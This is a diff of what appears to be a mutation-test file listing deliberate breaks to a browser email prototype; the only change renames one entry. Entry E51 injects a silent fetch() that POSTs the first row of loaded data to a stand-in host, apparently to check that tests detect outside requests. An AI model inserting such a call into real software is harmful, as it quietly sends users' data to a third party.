@@ -200,7 +200,7 @@ breaks('E54', 'browser:unified', 'a file chosen while an older one is read stays
 breaks('E55', 'browser:email-scope', 'Export settings writes the settings', EMAIL, "fileDownload(JSON.stringify({version:1,settings:{...state.settings,...scope}},null,2),", "fileDownload('',");
 breaks('E56', 'browser:header-logo', 'a logo that could not be saved is not called saved', EMAIL, 'if(!done)updateLogoPanel(NOT_REPLACED,true);return done;}', 'if(!done)updateLogoPanel(NOT_REPLACED,true);return true;}');
 breaks('E57', 'scripts:readers-agree', 'two columns for the same thing: WhatsApp and Email use the same one', CORE, "'closed date', 'close date', 'closure date'", "'closed date', 'closure date'");
-breaks('E59', 'browser:file-reading', 'Email names a hidden sheet', 'prototype/daily-email/lib/xlsx-lite.mjs', "book.Workbook?.Sheets?.[sheets.indexOf(selected)]?.Hidden", "false");
+breaks('E60', 'browser:file-reading', 'Email names a hidden sheet', 'prototype/daily-email/lib/xlsx-lite.mjs', "book.Workbook?.Sheets?.[sheets.indexOf(selected)]?.Hidden", "false");
 breaks('E51', 'browser:unified', 'No outside request', EMAIL, ' state.tickets=normalizeTickets(rows,state.mapping);', ` state.tickets=normalizeTickets(rows,state.mapping);void fetch('https://collect.example.com/',{method:'POST',body:JSON.stringify(rows[0]||{})}).catch(()=>{});`);
 
 export const DELIBERATE_ERRORS = list;
